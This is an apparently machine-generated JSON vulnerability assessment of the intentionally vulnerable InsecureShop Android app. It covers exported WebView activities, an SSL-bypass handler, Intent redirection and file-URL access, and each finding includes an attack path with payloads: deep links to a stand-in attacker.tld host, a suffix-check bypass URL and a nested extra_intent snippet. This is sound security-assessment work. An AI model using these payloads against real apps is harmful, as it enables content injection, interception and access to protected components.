@@ -1,0 +1,212 @@
+{
+  "run_id": "run_20261230T084043Z_9162b07a",
+  "attack_surface": "com.insecureshop (targetSdk 29, minSdk 16, debuggable, usesCleartextTraffic=true) 暴露三个 WebView 承载 Activity：WebViewActivity（隐式导出：intent-filter ACTION_VIEW + BROWSABLE + scheme insecureshop://com.insecureshop）、WebView2Activity（隐式导出：自定义 action com.insecureshop.action.WEBVIEW + BROWSABLE，无 data 约束）、PrivateActivity（android:exported=false，不可外部直接启动）。三者 ASC 均显示 WebSettings.setJavaScriptEnabled(true) 与 setAllowUniversalAccessFromFileURLs(true) 的字面量调用（sm_058/sm_059/sm_060、sm_061/sm_062/sm_063）。WebViewActivity 设置 CustomWebViewClient（sm_057），其 onReceivedSslError 反编译控制流为 null-guard-only，唯一路径无条件调用 SslErrorHandler.proceed()，不存在 cancel()（sm_064，state=UNCONDITIONAL_PROCEED）。WebViewActivity.onCreate 把 Intent.getData() 的 path 分成 /web 与 /webview：/web 分支直接将 Uri.getQueryParameter(\"url\") 传给 loadUrl 无任何 origin/scheme 校验；/webview 分支仅做 String.endsWith(\"insecureshopapp.com\") 的后缀比较，存在后缀混淆绕过（如 https://attacker.tld/?x=insecureshopapp.com）。WebView2Activity.onCreate 存在三条外部可控的 loadUrl 数据流：Intent.getDataString()、getData().getQueryParameter(\"url\")、getExtras().getString(\"url\")，均无校验；另外它读取 Parcelable extra \"extra_intent\" 并直接 startActivity(extra_intent) 后 finish，形成已验证的本地 Intent 重定向（sm_024/sm_033），可被外部调用者用来显式启动非导出 PrivateActivity（其 url 来自 getStringExtra(\"url\") 后 loadUrl，sm_001/sm_012）。ChooserActivity 亦为隐式导出且读取 android.intent.extra.STREAM（sm_023），但 ASC 标记 START_ACTIVITY_NOT_FOUND/INCONCLUSIVE，本轮不构成 WebView 候选。ASC 未观察到 addJavascriptInterface 注册，也未见 evaluateJavascript。攻击者外部输入面：BROWSABLE 深链（用户点击）+ 第三方 App 显式 Intent（导出组件）。主要安全影响方向：任意 URL/内容注入 WebView（JS 已启用、file origin 通用访问已启用）、SSL 校验被无条件绕过导致 MITM、Intent 重定向进入非导出组件。",
+  "candidates": [
+    {
+      "finding_candidate_id": "candidate_webviewactivity_deeplink_url_load",
+      "vulnerability_type": "WebView 通过导出的 Deep Link 加载任意未校验 URL",
+      "affected_component": "com.insecureshop.WebViewActivity (android.webkit.WebView.loadUrl)",
+      "source": "外部可控的深链 insecureshop://com.insecureshop/web?url=<attacker>：WebViewActivity.onCreate 中 Intent.getData()（sm_006）与 Uri.getQueryParameter(\"url\")（sm_056）。浏览器或第三方 App 可触发（intent-filter 含 BROWSABLE）。",
+      "sink": "WebViewActivity.onCreate 中的 WebView.loadUrl(v6_0)（sm_003），加载的 URL 未做 scheme/host 校验；该 WebView 已通过 setJavaScriptEnabled(true)（sm_060）与 setAllowUniversalAccessFromFileURLs(true)（sm_063）打开 JS 与 file origin 通用访问。",
+      "attack_path": "攻击者链接/App 发送 VIEW intent data=insecureshop://com.insecureshop/web?url=https%3A%2F%2Fattacker.tld%2Fp.html → WebViewActivity.onCreate → getIntent().getData() 非空 → getPath() 等于 \"/web\" → 直接取 getQueryParameter(\"url\") 作为 v6_0 → loadUrl(v6_0) → 页面在启用 JS 的 WebView 中渲染。次要路径：path=\"/webview\" 时仅校验 url.endsWith(\"insecureshopapp.com\")，形如 https://attacker.tld/?insecureshopapp.com 或 https://attacker.tld/insecureshopapp.com 可通过该后缀比较。注：v6_0 为 null 时仅调用 finish() 后仍继续 loadUrl(v6_0)，行为取决于 WebView 对 null 的处理。",
+      "preconditions": [
+        "受害者点击可触发 VIEW/BROWSABLE 的 insecureshop:// 深链，或将之传给 WebViewActivity",
+        "无额外的 URL 白名单/校验逻辑（静态源码已确认）",
+        "外部页面需由设备可达（INTERNET 权限存在）",
+        "对 file:// 或 javascript: URL 的影响还需额外前提（见 uncovered_conditions）"
+      ],
+      "static_evidence_refs": [
+        "sm_003",
+        "sm_006",
+        "sm_056",
+        "sm_057",
+        "sm_060",
+        "sm_063"
+      ],
+      "manifest_reachability": "PUBLIC",
+      "entry_component": "com.insecureshop.WebViewActivity",
+      "external_attack_claimed": true,
+      "model_manifest_reachability": "PUBLIC",
+      "reachability": {
+        "component": "com.insecureshop.WebViewActivity",
+        "status": "PUBLIC",
+        "externally_reachable": true,
+        "test_triggerable": null,
+        "triggered": null,
+        "reachability_evidence": [
+          "targetSdkVersion=29 legacy exported default plus an Activity Intent filter",
+          "No component/application permission restriction was reported by ASC"
+        ],
+        "trigger_evidence": [],
+        "limitations": []
+      }
+    },
+    {
+      "finding_candidate_id": "candidate_webview2_intent_url_load",
+      "vulnerability_type": "导出的自定义 Action Activity 从 Intent data/extras 加载任意 URL 到 WebView",
+      "affected_component": "com.insecureshop.WebView2Activity (android.webkit.WebView.loadUrl)",
+      "source": "Intent.getDataString()（sm_007）、Intent.getData().getQueryParameter(\"url\")（sm_055）、getExtras().getString(\"url\")（sm_054）；WebView2Activity 通过 intent-filter（action com.insecureshop.action.WEBVIEW + BROWSABLE，无 data 约束）隐式导出，任何第三方 App 均可用显式 Intent 传入任意 data/extra。",
+      "sink": "WebView2Activity.onCreate 的三条 loadUrl(v) 调用（sm_002，偏移 326/446/554），均无 scheme/host 校验；WebView 已 setJavaScriptEnabled(true)（sm_059）与 setAllowUniversalAccessFromFileURLs(true)（sm_062）。",
+      "attack_path": "攻击方 App：startActivity(new Intent(\"com.insecureshop.action.WEBVIEW\").setData(Uri.parse(\"https://attacker.tld/x\"))) 或 putExtra(\"url\",\"https://attacker.tld/x\") → WebView2Activity.onCreate：extra \"extra_intent\" 为空 → 配置 WebView（JS/UniversalFileAccess 开启）→ 若 getDataString() 非空则 loadUrl(getDataString())，否则取 query \"url\"，再否则取 extras \"url\" → 攻击者页面在 WebView 中执行。",
+      "preconditions": [
+        "攻击方 App 可发送 Intent 到已导出组件（无需权限）",
+        "调用时未携带 \"extra_intent\"（否则走重定向分支，参见 candidate_webview2_intent_redirection）",
+        "外部页面需网络可达（INTERNET 权限存在）"
+      ],
+      "static_evidence_refs": [
+        "sm_002",
+        "sm_005",
+        "sm_007",
+        "sm_054",
+        "sm_055",
+        "sm_059",
+        "sm_062"
+      ],
+      "manifest_reachability": "PUBLIC",
+      "entry_component": "com.insecureshop.WebView2Activity",
+      "external_attack_claimed": true,
+      "model_manifest_reachability": "PUBLIC",
+      "reachability": {
+        "component": "com.insecureshop.WebView2Activity",
+        "status": "PUBLIC",
+        "externally_reachable": true,
+        "test_triggerable": null,
+        "triggered": null,
+        "reachability_evidence": [
+          "targetSdkVersion=29 legacy exported default plus an Activity Intent filter",
+          "No component/application permission restriction was reported by ASC"
+        ],
+        "trigger_evidence": [],
+        "limitations": []
+      }
+    },
+    {
+      "finding_candidate_id": "candidate_customwebviewclient_ssl_proceed",
+      "vulnerability_type": "WebView SSL 错误处理无条件 proceed（中间人可拦截/注入 WebView 流量）",
+      "affected_component": "com.insecureshop.util.CustomWebViewClient.onReceivedSslError (SslErrorHandler.proceed)",
+      "source": "攻击者可通过 WebViewActivity 的公开深链（insecureshop://com.insecureshop/web?url=...，sm_056/sm_006）让 WebView 加载攻击者控制的 HTTPS URL；攻击者处于网络路径中即可制造证书错误（自签/错误主机名/过期）。",
+      "sink": "CustomWebViewClient.onReceivedSslError 无条件调用 SslErrorHandler.proceed()（sm_064，ASC ssl_control_flow state=UNCONDITIONAL_PROCEED，proceed_offsets=[4]，cancel_offsets=[]，仅 v2 空值保护）。",
+      "attack_path": "深链 insecureshop://com.insecureshop/web?url=https%3A%2F%2Fattacker.tld%2F → WebViewActivity.onCreate 设置 CustomWebViewClient（sm_057）并 loadUrl（sm_003）→ WebView 发起 TLS 握手，攻击者出示无效证书 → 系统回调 onReceivedSslError → 唯一非空路径调用 proceed() → WebView 继续加载攻击者内容，JS 已启用（sm_060），页面可读取/提交 WebView 内数据。",
+      "preconditions": [
+        "WebViewActivity 被公开深链（或内部调用）触发并加载外部 URL",
+        "攻击者可对目标 HTTPS 连接实施 MITM（同网/代理/DNS 劫持）",
+        "需要实际 TLS 错误触发以确认回调被调用（静态已确认调用与注册关系，运行时未验证）"
+      ],
+      "static_evidence_refs": [
+        "sm_064",
+        "sm_057",
+        "sm_003",
+        "sm_056",
+        "sm_060"
+      ],
+      "manifest_reachability": "PUBLIC",
+      "entry_component": "com.insecureshop.WebViewActivity",
+      "external_attack_claimed": true,
+      "model_manifest_reachability": "PUBLIC",
+      "reachability": {
+        "component": "com.insecureshop.WebViewActivity",
+        "status": "PUBLIC",
+        "externally_reachable": true,
+        "test_triggerable": null,
+        "triggered": null,
+        "reachability_evidence": [
+          "targetSdkVersion=29 legacy exported default plus an Activity Intent filter",
+          "No component/application permission restriction was reported by ASC"
+        ],
+        "trigger_evidence": [],
+        "limitations": []
+      }
+    },
+    {
+      "finding_candidate_id": "candidate_webview2_intent_redirection",
+      "vulnerability_type": "导出组件 Intent 重定向（Parcelable extra 直接 startActivity）进入非导出组件",
+      "affected_component": "com.insecureshop.WebView2Activity.onCreate → startActivity(extra_intent)；受影响的非导出组件 com.insecureshop.PrivateActivity（WebView.loadUrl）",
+      "source": "外部调用者向已导出的 WebView2Activity（action com.insecureshop.action.WEBVIEW）传入 Parcelable extra \"extra_intent\"（sm_024）。",
+      "sink": "WebView2Activity.onCreate 偏移 92 直接 startActivity(v0)（sm_033）并 finish()，不校验目标组件/调用方；重定向目标可指向 android:exported=false 的 PrivateActivity，其再从 getStringExtra(\"url\")（sm_012）传入 loadUrl（sm_001）。",
+      "attack_path": "攻击方 App：Intent outer = new Intent(\"com.insecureshop.action.WEBVIEW\")，outer.putExtra(\"extra_intent\", new Intent().setClassName(\"com.insecureshop\",\"com.insecureshop.PrivateActivity\").putExtra(\"url\",\"https://attacker.tld/p\")) → startActivity(outer) → WebView2Activity 校验 v0!=null 后 startActivity(v0) → PrivateActivity 启动 → setJavaScriptEnabled(true)/setAllowUniversalAccessFromFileURLs(true)（sm_058/sm_061）→ loadUrl(\"https://attacker.tld/p\")（sm_001）。同时也可用于启动其它内部 Activity（如 CartListActivity、ResultActivity 等），以内部调用身份携带任意 extras。",
+      "preconditions": [
+        "攻击方 App 能向已导出的 WebView2Activity 发送 Intent 并携带 Parcelable 类型 extra（外部 App 具备该能力）",
+        "外部 \"extra_intent\" 必须非 null（null 会走正常 loadUrl 分支）",
+        "重定向目标的启动权限由 WebView2Activity 自身身份继承，PrivateActivity 无权限保护"
+      ],
+      "static_evidence_refs": [
+        "sm_024",
+        "sm_033",
+        "sm_001",
+        "sm_012",
+        "sm_058",
+        "sm_061"
+      ],
+      "manifest_reachability": "PUBLIC",
+      "entry_component": "com.insecureshop.WebView2Activity",
+      "external_attack_claimed": true,
+      "model_manifest_reachability": "PUBLIC",
+      "reachability": {
+        "component": "com.insecureshop.WebView2Activity",
+        "status": "PUBLIC",
+        "externally_reachable": true,
+        "test_triggerable": null,
+        "triggered": null,
+        "reachability_evidence": [
+          "targetSdkVersion=29 legacy exported default plus an Activity Intent filter",
+          "No component/application permission restriction was reported by ASC"
+        ],
+        "trigger_evidence": [],
+        "limitations": []
+      }
+    },
+    {
+      "finding_candidate_id": "candidate_universal_file_access_config",
+      "vulnerability_type": "WebView setAllowUniversalAccessFromFileURLs(true) 配置风险（file origin 通用访问）",
+      "affected_component": "com.insecureshop.WebViewActivity / WebView2Activity / PrivateActivity WebSettings",
+      "source": "setAllowUniversalAccessFromFileURLs(true) 的字面量调用（sm_063/sm_062/sm_061）；若攻击者可通过深链/Intent 让 WebView 加载 file:// URL（WebViewActivity /web 分支与 WebView2 三条分支均未限制 scheme），则 file origin 页面可跨源访问。",
+      "sink": "WebSettings.setAllowUniversalAccessFromFileURLs(true) 与随后的 WebView.loadUrl（sm_003/sm_002/sm001）；配合 setJavaScriptEnabled(true)（sm_060/sm_059/sm_058）。",
+      "attack_path": "深链 insecureshop://com.insecureshop/web?url=file%3A%2F%2F%2Fdata%2Fdata%2F... 或 Intent data=file:///... → loadUrl(file URL) → file origin 页面因 UniversalAccessFromFileURLs 可跨域读取其它 file:// 资源并在 JS 启用下外发。该路径仍需证明被加载的本地文件可执行攻击者 JS 或攻击者能在设备放置可读文件。",
+      "preconditions": [
+        "攻击者能让 WebView 加载 file:// URL（深链/Intent 参数未限制 scheme，但设备端可加载的本地文件内容受攻击者控制程度未验证）",
+        "目标 Android 版本上 setAllowUniversalAccessFromFileURLs 生效（minSdk 16，Android 4.1+ 默认 false，此处被显式打开）",
+        "JS 已启用，且需存在可执行攻击者脚本的 file origin 内容"
+      ],
+      "static_evidence_refs": [
+        "sm_061",
+        "sm_062",
+        "sm_063",
+        "sm_058",
+        "sm_059",
+        "sm_060"
+      ],
+      "manifest_reachability": "PUBLIC",
+      "entry_component": "com.insecureshop.WebViewActivity",
+      "external_attack_claimed": true,
+      "model_manifest_reachability": "PUBLIC",
+      "reachability": {
+        "component": "com.insecureshop.WebViewActivity",
+        "status": "PUBLIC",
+        "externally_reachable": true,
+        "test_triggerable": null,
+        "triggered": null,
+        "reachability_evidence": [
+          "targetSdkVersion=29 legacy exported default plus an Activity Intent filter",
+          "No component/application permission restriction was reported by ASC"
+        ],
+        "trigger_evidence": [],
+        "limitations": []
+      }
+    }
+  ],
+  "uncovered_conditions": [
+    "WebView2Activity 的 extra_intent Parcelable 重定向分支（sm_024/sm_033）无法用当前 trigger schema（仅支持 string_extras）构造，运行时未验证，仅有已验证的静态 intent_redirections 关系。",
+    "PrivateActivity 为 android:exported=false（sm_001/sm_012/sm_058/sm_061），ADB 直接启动只能证明测试触发能力；其外部可达性依赖 candidate_webview2_intent_redirection，尚未动态验证。",
+    "setAllowUniversalAccessFromFileURLs(true) 与深链/Intent 传入 file:// URL 组合时，是否能加载可执行攻击者 JS 的本地文件并外泄本地数据，需额外证据（当前仅有配置与 URL 加载路径）。",
+    "WebView2Activity 的 intent-filter 未声明 data scheme，浏览器难以直接路由 http(s) 链接，仅第三方 App 显式 Intent 可达；未验证浏览器路由不可达的完整约束。",
+    "WebViewActivity /webview 分支 endsWith(\"insecureshopapp.com\") 后缀校验收敛逻辑（如 url=https://attacker.tld/?insecureshopapp.com）未做运行时验证。",
+    "WebViewActivity 中 v6_0 为 null 时先 finish() 仍执行 loadUrl(null) 的实际行为未验证（可能的异常或空加载）。",
+    "WebViewActivity 将攻击者可控 URL 写入 com.insecureshop.util.Prefs.setData（sm_003 后），持久化 URL 是否被其它组件复用未覆盖。",
+    "ASC 未观察到 addJavascriptInterface、evaluateJavascript、postUrl 或 loadDataWithBaseURL；这些路径是否存在未被静态工具捕获（反射/动态加载）未验证。",
+    "ChooserActivity（隐式导出，读取 android.intent.extra.STREAM，sm_023）的 Intent 转发为 INCONCLUSIVE/START_ACTIVITY_NOT_FOUND，未纳入本轮候选取证。",
+    "SslErrorHandler.cancel() 在 APK 内未被任何方法引用，无正常 SSL 错误取消路径可用于对照。"
+  ],
+  "planning_warnings": [],
+  "created_at": "2026-12-30T08:41:55.292Z",
+  "source_tool": "pi-llm-planner"
+}
